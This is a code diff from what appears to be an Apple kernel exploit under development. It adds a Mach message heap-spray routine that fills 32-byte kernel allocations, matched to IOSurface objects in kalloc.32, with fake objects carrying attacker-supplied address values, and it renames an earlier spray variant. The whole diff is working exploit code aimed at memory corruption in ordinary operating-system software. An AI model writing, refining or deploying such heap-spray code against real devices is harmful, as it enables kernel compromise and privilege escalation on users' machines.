@@ -235,7 +235,7 @@ static int spraySurfaces(int n, int vary) {
   return made;
 }
 
-static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+static void spray_fake_objects_0(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
     // 32-byte payload to match the IOSurface object size (kalloc.32)
     uint8_t payload[32];
     *(uint64_t*)(payload + 0) = addr_offset_0;
@@ -321,6 +321,43 @@ static void spray_fake_objects_3(int count, uint64_t addr_offset_0, uint64_t add
         mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
         
         // CRITICAL FIX: Insert send right so mach_msg doesn't fail
+        mach_port_insert_right(mach_task_self(), port, port, MACH_MSG_TYPE_MAKE_SEND);
+        
+        msg.header.msgh_remote_port = port;
+        mach_msg(&msg.header, MACH_SEND_MSG, msg.header.msgh_size, 0, MACH_PORT_NULL, 0, 0);
+    }
+}
+
+static void spray_fake_objects(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+    // 32 bytes (4 uint64_t) to match the exact object size (x20 = 0x20 from earlier logs)
+    uint64_t payload[4] = { 
+        addr_offset_0, 
+        addr_offset_8, 
+        0x4141414141414141, 
+        0x4242424242424242 
+    };
+    
+    struct {
+        mach_msg_header_t header;
+        mach_msg_body_t body;
+        mach_msg_ool_descriptor_t desc;
+    } msg;
+    
+    msg.header.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_MAKE_SEND, 0) | MACH_MSGH_BITS_COMPLEX;
+    msg.header.msgh_size = sizeof(msg);
+    msg.header.msgh_local_port = MACH_PORT_NULL;
+    msg.body.msgh_descriptor_count = 1;
+    msg.desc.address = payload;
+    msg.desc.size = sizeof(payload); // Exactly 32 bytes
+    msg.desc.deallocate = FALSE;
+    msg.desc.copy = MACH_MSG_VIRTUAL_COPY;
+    msg.desc.type = MACH_MSG_OOL_DESCRIPTOR;
+
+    for (int i = 0; i < count; i++) {
+        mach_port_t port;
+        mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
+        
+        // Insert send right so mach_msg doesn't fail
         mach_port_insert_right(mach_task_self(), port, port, MACH_MSG_TYPE_MAKE_SEND);
         
         msg.header.msgh_remote_port = port;
